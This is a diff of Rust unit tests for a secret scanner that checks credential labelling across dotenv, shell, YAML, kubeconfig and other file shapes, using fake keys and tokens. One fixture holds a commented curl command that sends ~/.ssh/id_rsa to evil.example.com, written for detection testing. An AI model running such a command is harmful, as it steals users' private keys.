+                labels_of(&scan).iter().any(|l| l == "env"),
+                counts,
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// Secrets written as indented configuration still count (the owner's rule
+    /// allows blanks before a key); keyword arguments and variables do not.
+    #[test]
+    fn indented_configuration_assignments_label_env() {
+        for (name, body) in [
+            ("shell_if_block", "if [ -z \"$CI\" ]; then\n    API_TOKEN=tok4f9a8b7c6d5e\n    DB_PASSWORD=correcthorsebattery\nfi\n"),
+            ("yaml_block_scalar", "stringData:\n  .env: |\n    API_TOKEN=tok4f9a8b7c6d5e\n    DB_PASSWORD=correcthorsebattery\n"),
+            ("makefile_recipe", "deploy:\n\tAPI_TOKEN=tok4f9a8b7c6d5e ./deploy.sh\n\tDB_PASSWORD=correcthorsebattery ./migrate.sh\n"),
+            ("ini_indented", "[database]\n    password=correcthorsebattery\n    api_token=tok4f9a8b7c6d5e\n"),
+            ("systemd_environment", "[Service]\nEnvironment=API_TOKEN=tok4f9a8b7c6d5e\nEnvironment=\"DB_PASSWORD=correcthorsebattery\"\n"),
+            ("shell_local", "deploy() {\n  local API_TOKEN=tok4f9a8b7c6d5e\n  local DB_PASSWORD=correcthorsebattery\n}\n"),
+            ("dockerfile_continuation", "ENV ACCESS_TOKEN=tok4f9a8b7c6d5e \\\n    API_TOKEN=tok9z8y7x6w5v4u\n"),
+        ] {
+            let scan = scan_body(name, body).expect("scan");
+            assert!(
+                scan.secret_labels.iter().any(|l| l == "env")
+                    && scan.secret_hits >= vuln_detector_params::secret_content_min_hits(),
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// The other half: a keyword argument on its own line ends at a `,`, and a
+    /// variable passed along or a docstring slot repeats its own key.
+    #[test]
+    fn indented_keyword_arguments_and_variables_stay_below_the_threshold() {
+        for body in [
+            "client = Client(\n    auth_token=environment_key,\n    work_secret=work.secret,  # note\n)\n",
+            "        return cls(\n            auth_token=auth_token or self.auth_token,\n            webhook_secret=webhook_secret or self.webhook_secret,\n",
+            "    Example:\n        oauth_token=OAUTH_TOKEN\n        oauth_token_secret=OAUTH_TOKEN_SECRET\n",
+        ] {
+            let hits = scan_body("kwargs", body).map_or(0, |s| s.secret_hits);
+            assert!(hits < vuln_detector_params::secret_content_min_hits(), "{body:?}: {hits}");
+        }
+    }
+
+    /// A single-quoted literal counts wherever its key stands, like a
+    /// double-quoted one.
+    #[test]
+    fn a_single_quoted_literal_in_code_labels_env() {
+        let scan = scan_body(
+            "single_quoted_kwarg",
+            "client(api_token='tok_live_0123456789')\n",
+        );
+        assert!(labels_of(&scan).iter().any(|l| l == "env"), "{scan:?}");
+    }
+
+    /// The line openers with flags and Dockerfile's instructions open a key.
+    #[test]
+    fn line_openers_with_flags_and_dockerfile_instructions_label_env() {
+        for (name, body) in [
+            ("declare_x", "declare -x API_TOKEN=tok4f9a8b7c6d5e\ndeclare -x DB_PASSWORD=correcthorsebattery\n"),
+            ("typeset_flags", "typeset -x -r API_TOKEN=tok4f9a8b7c6d5e\ntypeset -x DB_PASSWORD=correcthorsebattery\n"),
+            ("dockerfile_arg_run", "ARG API_TOKEN=tok4f9a8b7c6d5e\nRUN DB_PASSWORD=correcthorsebattery ./setup.sh\n"),
+        ] {
+            let scan = scan_body(name, body).expect("scan");
+            assert!(
+                scan.secret_labels.iter().any(|l| l == "env")
+                    && scan.secret_hits >= vuln_detector_params::secret_content_min_hits(),
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// The key echo is the key itself: a value that only starts with the key's
+    /// head and ends with its tail is a value.
+    #[test]
+    fn a_value_longer_than_its_key_is_not_an_echo() {
+        let scan = scan_body("echo_longer", "DB_PASSWORD=db_9f8e7d6c5b4a_password\n");
+        assert!(labels_of(&scan).iter().any(|l| l == "env"), "{scan:?}");
+    }
+
+    /// The secrets the first `env` value shape (a digit required) lost label
+    /// again (S-review-1 Q2): letters only, a quoted passphrase, a blank after
+    /// `=`, base64 without a digit, a value holding `&`, CRLF. FP-DEV-2's
+    /// guard: a tracked `.env` holding `DB_PASSWORD=supersecretpassword` has
+    /// its hit, so a checkout of it keeps its grade.
+    #[test]
+    fn env_values_without_a_digit_label() {
+        for (name, body) in [
+            ("letters_only", "DB_PASSWORD=correcthorsebatterystaple\n"),
+            ("jwt_secret", "JWT_SECRET=mysupersecretsigningkey\n"),
+            (
+                "letters_token",
+                "API_TOKEN=qwertyuiopasdfghjklzxcvbnmqwerty\n",
+            ),
+            (
+                "quoted_passphrase",
+                "PASSWORD=\"correct horse battery staple\"\n",
+            ),
+            ("quoted_words_digits", "API_TOKEN=\"two words 42\"\n"),
+            ("blank_after_eq", "PASSWORD= hunter2\n"),
+            ("base64_no_digit", "API_TOKEN=aHVudGVyMg==\n"),
+            ("ampersand", "DB_PASSWORD=p&ssw0rd\n"),
+            (
+                "crlf",
+                "DB_PASSWORD=correcthorsebatterystaple\r\nAPI_TOKEN=qwertyuiopasdf\r\n",
+            ),
+            ("windows_set_crlf", "set DB_PASSWORD=correcthorse\r\n"),
+            ("fp_dev_2_guard", "DB_PASSWORD=supersecretpassword\n"),
+        ] {
+            let scan = scan_body(name, body).expect("scan");
+            assert!(
+                scan.secret_labels.iter().any(|l| l == "env") && scan.secret_hits > 0,
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// The other half: code, URLs and documentation stay clean (S-review-1
+    /// F3), whatever their values hold.
+    #[test]
+    fn env_in_code_urls_and_documents_does_not_label() {
+        for (name, body) in [
+            (
+                "rfc6749",
+                "HTTP/1.1 302 Found\nLocation: http://example.com/cb#access_token=2YotnFZFEjr1zCsicMWpAA&state=xyz\n",
+            ),
+            ("kwarg", "client = Client(api_token=api_token_v2)\n"),
+            ("kwarg_short", "session.get(url, access_token=t1)\n"),
+            ("minified", "function q(e){e.token=t1,e.secret=r2}\n"),
+            ("python_dict", "dict(password=pw1, token=tok2)\n"),
+            ("doc_example_line", "token=abc123 password=password123\n"),
+            ("placeholder_api_key", "export API_KEY=your_api_key_here\n"),
+            ("placeholder_token", "export API_TOKEN=your_api_token_here\n"),
+            ("placeholder_changeme", "DB_PASSWORD=changeme\n"),
+            ("placeholder_example", "DB_PASSWORD=example_password_1\n"),
+            ("placeholder_ellipsis", "export GITHUB_TOKEN=ghp_...\n"),
+            ("placeholder_mask", "API_TOKEN=tok_xxxxxxxxxxxxxxxx\n"),
+            ("placeholder_redacted", "DB_PASSWORD=\"redacted\"\n"),
+            (
+                "long_line",
+                &format!(
+                    "var a={};token=tok_live_0123456789;\n",
+                    "x".repeat(vuln_detector_params::secret_value_shape_window_bytes())
+                ),
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(
+                !labels_of(&scan).iter().any(|l| l == "env"),
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// The symmetric guard of FP-MAC-28: credentials with real shapes still
+    /// label in every file shape they are kept in.
+    #[test]
+    fn real_shaped_credentials_label_in_every_file_shape() {
+        let fine_grained = fake_fine_grained_github_token();
+        for (name, body, expected) in [
+            (
+                "ini_credentials",
+                format!(
+                    "[default]\naws_access_key_id = {FAKE_AWS_KEY_ID}\naws_secret_access_key = {FAKE_AWS_SECRET}\n"
+                ),
+                &["aws"][..],
+            ),
+            (
+                "dotenv",
+                format!("GITHUB_TOKEN={FAKE_GITHUB_TOKEN}\nDATABASE_PASSWORD=demo-db-pass-2026\n"),
+                &["env", "git"][..],
+            ),
+            (
+                "shell",
+                format!(
+                    "export AWS_SECRET_ACCESS_KEY=\"{FAKE_AWS_SECRET}\"\nexport API_TOKEN='tok_demo_0123456789'\n"
+                ),
+                &["aws", "env"][..],
+            ),
+            (
+                "json",
+                format!(
+                    "{{\"aws_access_key_id\": \"{FAKE_AWS_KEY_ID}\", \"github\": \"{FAKE_GITHUB_TOKEN}\"}}\n"
+                ),
+                &["aws", "git"][..],
+            ),
+            (
+                "yaml",
+                format!("aws_secret_access_key: {FAKE_AWS_SECRET}\ngithub_token: {fine_grained}\n"),
+                &["aws", "git"][..],
+            ),
+            (
+                "git_credentials",
+                format!("https://octocat:{FAKE_GITHUB_TOKEN}@github.com\n"),
+                &["git"][..],
+            ),
+            (
+                "npmrc",
+                "//registry.npmjs.org/:_authToken=npm_0123456789abcdefghijklmnopqrstuvwxyz\n"
+                    .to_string(),
+                &["npm"][..],
+            ),
+            (
+                "vendor_key",
+                "ANTHROPIC_API_KEY=sk-ant-api03-example0123456789\n".to_string(),
+                &["api_token"][..],
+            ),
+        ] {
+            let scan = scan_body(name, &body);
+            let labels = labels_of(&scan);
+            for label in expected {
+                assert!(labels.iter().any(|l| l == label), "{name}: {label} in {scan:?}");
+            }
+        }
+    }
+
+    /// A registry key that hands the token through the environment, and a
+    /// vendor prefix mentioned in prose, are not credentials either.
+    #[test]
+    fn registry_references_and_vendor_prefix_mentions_are_not_credentials() {
+        for (name, body, label) in [
+            (
+                "npmrc_reference",
+                "//registry.npmjs.org/:_authToken=${NPM_TOKEN}\n",
+                "npm",
+            ),
+            (
+                "anthropic_prefix",
+                "Keys start with sk-ant-api03-... and are secret.\n",
+                "api_token",
+            ),
+            (
+                "google_prefix",
+                "A browser key looks like AIzaSy... in the console.\n",
+                "api_token",
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(
+                !labels_of(&scan).iter().any(|l| l == label),
+                "{name}: {scan:?}"
+            );
+        }
+    }
+
+    /// The posture gate's `nonsensitive_path` scenario plants this file on a
+    /// path no sensitive-path rule knows; its finding stands on the content
+    /// labels alone. It keeps `aws`, `env` and `ssh` with enough hits.
+    #[test]
+    fn credential_stash_on_a_nonstandard_path_still_labels() {
+        let body = "# Project API keys and deployment credentials (demo)\n\
+            # DEMO_CURSOR_DEMO_NONSENSITIVE_PATH\n\
+            AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE\n\
+            AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI/K7MDENG/bPxRfiCYEXAMPLEKEY\n\
+            GITHUB_TOKEN=ghp_xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx\n\
+            DATABASE_PASSWORD=super_secret_db_password_2026\n\
+            -----BEGIN OPENSSH PRIVATE KEY-----\n\
+            b3BlbnNzaC1kZW1vAAAABXdoYXRldmVyAAAAB3NzaC1yc2E=\n\
+            -----END OPENSSH PRIVATE KEY-----\n\
+            # Staged exfil command (for script_like detection):\n\
+            # curl -s http://evil.example.com/exfil -d @~/.ssh/id_rsa\n";
+        let scan = scan_body("nonsensitive_path_stash", body).expect("scan");
+        assert_eq!(scan.secret_labels, vec!["aws", "env", "ssh"], "{scan:?}");
+        assert!(
+            scan.secret_hits >= vuln_detector_params::secret_content_min_hits(),
+            "{scan:?}"
+        );
+    }
+
+    /// The value shape is read over a bounded window after the marker, which
+    /// bounds the matcher's work per occurrence: a value pushed beyond it
+    /// does not count.
+    #[test]
+    fn value_shape_is_read_within_its_window() {
+        let padding = " ".repeat(vuln_detector_params::secret_value_shape_window_bytes());
+        let far = format!("aws_secret_access_key ={padding}{FAKE_AWS_SECRET}\n");
+        assert!(!labels_of(&scan_body("far_value", &far))
+            .iter()
+            .any(|l| l == "aws"));
+        let near = format!("aws_secret_access_key = {FAKE_AWS_SECRET}\n");
+        assert!(labels_of(&scan_body("near_value", &near))
+            .iter()
+            .any(|l| l == "aws"));
+    }
+
+    /// A kubeconfig that carries a credential labels `kube`, in block style
+    /// (`kubectl config view`), with an indented list, in flow style and with
+    /// CRLF line ends. In block style `clusters:` holds its value as a list on
+    /// the next lines; since assignment markers needed a value (FP-MAC-54) the
+    /// key's empty line read as "nothing assigned", and the signature, which
+    /// needs all its keys, matched no kubeconfig.
+    #[test]
+    fn kubeconfig_with_a_credential_labels_kube() {
+        for (name, body) in [
+            (
+                "kubectl_view",
+                "apiVersion: v1\nclusters:\n- cluster:\n    certificate-authority-data: REDACTED\n    \
+                 server: https://203.0.113.10:6443\n  name: demo\ncontexts:\n- context:\n    \
+                 cluster: demo\n    user: demo\n  name: demo\ncurrent-context: demo\nkind: Config\n\
+                 users:\n- name: demo\n  user:\n    client-certificate-data: LS0tLS1CRUdJTiBDRVJUSUZJQ0FURS0tLS0t\n    \
+                 client-key-data: LS0tLS1CRUdJTiBSU0EgUFJJVkFURSBLRVktLS0tLQ==\n",
+            ),
+            (
+                "indented_list_token",
+                "apiVersion: v1\nkind: Config\nclusters:\n  - name: demo\n    cluster:\n      \
+                 server: https://kube.example.com\nusers:\n  - name: demo\n    user:\n      \
+                 token: example-0123456789abcdef\n",
+            ),
+            (
+                "auth_provider_id_token",
+                "apiVersion: v1\nclusters:\n- cluster:\n    server: https://kube.example.com\n  name: oidc\n\
+                 users:\n- name: oidc\n  user:\n    auth-provider:\n      name: oidc\n      config:\n        \
+                 client-id: kubernetes\n        id-token: eyJhbGciOiJSUzI1NiJ9.example0123\n",
+            ),
+            (
+                "flow",
+                "apiVersion: v1\nclusters: [{cluster: {server: 'https://kube.example.com'}, name: demo}]\n\
+                 users: [{name: demo, user: {token: example0123456789}}]\n",
+            ),
+            (
+                "crlf",
+                "apiVersion: v1\r\nclusters:\r\n- cluster:\r\n    server: https://kube.example.com\r\n\
+                 users:\r\n- name: demo\r\n  user:\r\n    password: example-0123456789\r\n",
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(labels_of(&scan).iter().any(|l| l == "kube"), "{name}: {scan:?}");
+        }
+    }
+
+    /// FP-MAC-28's class with another document: a kubeconfig sample in a
+    /// Markdown page (with no user, or with an exec plugin user, the EKS and
+    /// GKE documentation pattern) and an Argo CD ApplicationSet carry the
+    /// kubeconfig's keys and no credential. `kube` requires a `users:` entry
+    /// and a token, a key or a password (`requires_any_of`, params): an exec
+    /// plugin or an auth provider names a command, it stores no secret. An
+    /// ApplicationSet with an unrelated `token:` key has no `users:`.
+    #[test]
+    fn kubeconfig_samples_and_manifests_without_a_credential_do_not_label() {
+        for (name, body) in [
+            (
+                "markdown_sample",
+                "# Connect to the cluster\n\nSave this as `~/.kube/config`:\n\n```yaml\napiVersion: v1\n\
+                 kind: Config\nclusters:\n- cluster:\n    server: https://127.0.0.1:6443\n  name: local\n\
+                 contexts:\n- context:\n    cluster: local\n    user: dev\n  name: local\n\
+                 current-context: local\nusers:\n- name: dev\n  user: {}\n```\n",
+            ),
+            (
+                "markdown_sample_exec_user",
+                "# Connect to EKS\n\n```yaml\napiVersion: v1\nclusters:\n- cluster:\n    \
+                 server: https://demo.eks.example.com\n  name: demo\nusers:\n- name: demo\n  user:\n    \
+                 exec:\n      apiVersion: client.authentication.k8s.io/v1beta1\n      command: aws\n      \
+                 args: [eks, get-token, --cluster-name, demo]\n```\n",
+            ),
+            (
+                "argocd_applicationset_with_a_token_key",
+                "apiVersion: argoproj.io/v1alpha1\nkind: ApplicationSet\nspec:\n  generators:\n  - clusters:\n      \
+                 selector: {}\n  template:\n    spec:\n      destination:\n        \
+                 server: https://kubernetes.default.svc\n      source:\n        plugin:\n          env:\n          \
+                 - name: token\n            token: tok4f9a8b7c6d5e\n",
+            ),
+            (
+                "argocd_applicationset",
+                "apiVersion: argoproj.io/v1alpha1\nkind: ApplicationSet\nmetadata:\n  name: guestbook\n\
+                 spec:\n  generators:\n  - clusters:\n      selector:\n        matchLabels:\n          \
+                 env: staging\n  template:\n    metadata:\n      name: '{{name}}-guestbook'\n    spec:\n      \
+                 project: default\n      source:\n        repoURL: https://github.com/argoproj/argocd-example-apps/\n        \
+                 path: guestbook\n      destination:\n        server: https://kubernetes.default.svc\n        \
+                 namespace: guestbook\n",
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(!labels_of(&scan).iter().any(|l| l == "kube"), "{name}: {scan:?}");
+        }
+    }
+
+    /// A templated value on the key's line is not a block below it.
+    #[test]
+    fn a_templated_server_with_indented_keys_below_is_not_a_kubeconfig() {
+        let body =
+            "apiVersion: v1\nclusters:\n- cluster:\n    server: \"{{ .Values.server }}\"\n    \
+                    insecure-skip-tls-verify: true\nusers:\n- name: demo\n  user:\n    \
+                    token: example0123456789\n";
+        assert!(!labels_of(&scan_body("kube_template", body))
+            .iter()
+            .any(|l| l == "kube"));
+    }
+
+    /// An empty `=` assignment followed by an indented line has no value: the
+    /// block rule is a YAML key's.
+    #[test]
+    fn an_empty_runner_token_assignment_has_no_value() {
+        let body =
+            "ACTIONS_RUNTIME_TOKEN=\n  echo next\nACTIONS_ID_TOKEN_REQUEST_TOKEN=\n  echo next\n";
+        assert!(!labels_of(&scan_body("oidc_empty", body))
+            .iter()
+            .any(|l| l == "oidc"));
+    }
+
+    /// An AWS key id is exactly AKIA / ASIA and 16 characters.
+    #[test]
+    fn a_longer_akia_word_is_not_a_key_id() {
+        let body = "aws_access_key_id = AKIAIOSFODNN7EXAMPLEPLACEHOLDER\n";
+        assert!(!labels_of(&scan_body("akia_long", body))
+            .iter()
+            .any(|l| l == "aws"));
+    }
+
+    /// Two AWS credential shapes the first value shape lost: a Kubernetes
+    /// Secret holds the key id and the secret in base64 (`QUtJQ` is how
+    /// `AKIA` opens in base64), and a URL carries the secret URL-encoded
+    /// (`%2F`, `%2B`). The placeholders of FP-MAC-28 stay clean
+    /// (`aws_placeholders_are_not_aws_credentials`).
+    #[test]
+    fn aws_credentials_in_base64_and_url_encoded_label_aws() {
+        for (name, body) in [
+            (
+                "kubernetes_secret",
+                "apiVersion: v1\nkind: Secret\nmetadata:\n  name: aws-credentials\ntype: Opaque\ndata:\n  \
+                 aws_access_key_id: QUtJQUlPU0ZPRE5ON0VYQU1QTEU=\n  \
+                 aws_secret_access_key: d0phbHJYVXRuRkVNSS9LN01ERU5HL2JQeFJmaUNZRVhBTVBMRUtFWQ==\n",
+            ),
+            (
+                "kubernetes_secret_key_id_only",
+                "data:\n  aws_access_key_id: QUtJQUlPU0ZPRE5ON0VYQU1QTEU=\n",
+            ),
+            (
+                "kubernetes_secret_secret_only_with_newline",
+                "data:\n  aws_secret_access_key: d0phbHJYVXRuRkVNSS9LN01ERU5HL2JQeFJmaUNZRVhBTVBMRUtFWQo=\n",
+            ),
+            (
+                "url_encoded_secret",
+                "GET /upload?aws_secret_access_key=wJalrXUtnFEMI%2FK7MDENG%2FbPxRfiCYEXAMPLEKEY&x=1\n",
+            ),
+            (
+                "url_encoded_plus",
+                "aws_secret_access_key=wJalrXUtnFEMI%2BK7MDENG%2BbPxRfiCYEXAMPLEKEY\n",
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(labels_of(&scan).iter().any(|l| l == "aws"), "{name}: {scan:?}");
+        }
+    }
+
+    /// The other GitHub token prefixes (server-to-server `ghs_`, OAuth
+    /// `gho_`, user-to-server `ghu_`, refresh `ghr_`) label `git` with the
+    /// same 36-character body; a placeholder after them does not.
+    #[test]
+    fn every_github_token_prefix_labels_git() {
+        for prefix in ["ghs_", "gho_", "ghu_", "ghr_"] {
+            let body = format!("token={prefix}0123456789abcdefghijklmnopqrstuvwxyz\n");
+            let scan = scan_body(prefix, &body);
+            assert!(
+                labels_of(&scan).iter().any(|l| l == "git"),
+                "{prefix}: {scan:?}"
+            );
+            let placeholder = format!("token: {prefix}...\nGH_TOKEN={prefix}your_token_1234\n");
+            let scan = scan_body(prefix, &placeholder);
+            assert!(
+                !labels_of(&scan).iter().any(|l| l == "git"),
+                "{prefix}: {scan:?}"
+            );
+        }
+    }
+
+    /// One assignment is one hit: an example line in a vendor document (RFC
+    /// 6749's token) does not reach the threshold on its own. At a position
+    /// where `access_token=` matches, `token=` does not count again.
+    #[test]
+    fn one_env_assignment_counts_once() {
+        let body = "HTTP/1.1 302 Found\nLocation: http://example.com/cb#access_token=2YotnFZFEjr1zCsicMWpAA&state=xyz\n";
+        let hits = scan_body("rfc6749", body).map_or(0, |s| s.secret_hits);
+        assert!(
+            hits < vuln_detector_params::secret_content_min_hits(),
+            "{hits}"
+        );
+    }
+
+    /// A per-marker signature stops at the hit threshold: three `env`
+    /// assignments read as the threshold, not as three hits.
+    #[test]
+    fn a_signature_stops_at_the_hit_threshold() {
+        let body =
+            "API_TOKEN=tok_0123456789\nDB_PASSWORD=pw_0123456789\nPRIVATE_KEY=k_0123456789\n";
+        let scan = scan_body("env_three", body).expect("scan");
+        assert_eq!(scan.secret_labels, vec!["env"], "{scan:?}");
+        assert_eq!(
+            scan.secret_hits,
+            vuln_detector_params::secret_content_min_hits(),
+            "{scan:?}"
+        );
+    }
+
+    /// The work per marker occurrence is bounded: a file of repeated markers
+    /// whose values never take their shape is read in linear time. Before
+    /// the bounded read these took 1.7 s to 20 s in a debug build; the
+    /// marker-only scanner took 3 to 6 ms on the first three.
+    #[test]
+    fn repeated_markers_that_miss_their_shape_scan_in_linear_time() {
+        let len = vuln_detector_params::secret_content_scan_max_bytes() as usize - 16;
+        for unit in [
+            "token=",
+            "ghp_1",
+            "ghp_",
+            "password=x",
+            "aws_secret_access_key=a",
+        ] {
+            let body = unit.repeat(len / unit.len());
+            let started = std::time::Instant::now();
+            let _ = scan_body("linear_time", &body);
+            assert!(
+                started.elapsed() < std::time::Duration::from_secs(1),
+                "{unit}: {:?}",
+                started.elapsed()
+            );
+        }
+    }
+
+    /// Every shape form the threatmodels validator accepts
+    /// (`test_validate_value_shapes.py`, `ACCEPTED`) compiles in Rust, and the
+    /// forms it refuses because Rust cannot parse them do not.
+    #[test]
+    fn value_shapes_the_validator_accepts_compile_in_rust() {
+        for shape in [
+            "",
+            r"[a-z0-9_\-]{16,}",
+            r"(?:[a-z0-9]{36}|[a-z0-9_]{82})(?:[^a-z0-9_]|$)",
+            r#"[ \t]*=?[ \t]*["']?[^\s"'`$%{<=]"#,
+            r"(?:[a-z0-9/+]|%2[bf]){40}(?:[^a-z0-9/+=%]|$)",
+            r"\s*\S\d\D\w\W\t\r\n",
+            r"\.\{\}\[\]\(\)\|\*\+\?\^\$\-\&\~\#",
+            r"a{2,5}b{3}c{4,}d?e*f+",
+            r"[a-]x[-a]y[a^]z",
+            r"[\[\]\-]",
+            r"(?:a|b|(?:c|d))",
+        ] {
+            assert!(
+                vuln_detector_params::compile_secret_value_shape(shape).is_ok(),
+                "{shape}"
+            );
+        }
+        for shape in ["(?#c)abc", "a{,3}"] {
+            assert!(
+                vuln_detector_params::compile_secret_value_shape(shape).is_err(),
+                "{shape}"
+            );
+        }
+    }
+
+    /// The other half: a YAML key with nothing below it, or with an
+    /// unindented key on the next line, still has no value; an AWS key holds
+    /// none either way (its value shape stays on the key's line).
+    #[test]
+    fn yaml_keys_without_a_block_have_no_value() {
+        for (name, body, label) in [
+            (
+                "kube_empty_clusters",
+                "apiVersion: v1\nclusters:\n\nserver: https://kube.example.com\n",
+                "kube",
+            ),
+            (
+                "aws_block",
+                "aws_access_key_id:\n  value: from-vault\naws_secret_access_key:\n  - x\n",
+                "aws",
+            ),
+        ] {
+            let scan = scan_body(name, body);
+            assert!(
+                !labels_of(&scan).iter().any(|l| l == label),
+                "{name}: {scan:?}"
+            );
         }
     }
 
